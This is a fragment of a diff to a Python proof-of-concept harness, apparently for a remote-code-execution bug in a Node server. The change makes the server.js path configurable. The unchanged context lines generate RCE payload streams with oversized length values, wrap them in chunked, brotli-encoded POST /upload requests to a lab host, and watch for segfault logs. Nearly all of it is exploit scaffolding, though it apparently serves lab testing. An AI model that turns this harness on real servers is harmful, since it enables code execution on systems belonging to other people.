@@ -10,7 +10,7 @@ first=poc.generate_rce_stream(prefix,0xffffff)+b'\x00'*3
 second=poc.rce_stage_two(0x7fffffff,256)
 def chunk(d): return f"{len(d):x}\r\n".encode()+d+b"\r\n"
 headers=b"POST /upload HTTP/1.1\r\nHost: lab\r\nContent-Type: application/json\r\nContent-Encoding: br\r\nTransfer-Encoding: chunked\r\nConnection: close\r\n\r\n"
-server=os.path.join(os.path.dirname(__file__),'server.js')
+server=os.environ.get('SERVER_JS') or os.path.join(os.path.dirname(__file__),'server.js')
 def one():
     if os.path.exists(LOG): os.unlink(LOG)
     env=os.environ.copy(); env['SEGV_LOG']=LOG
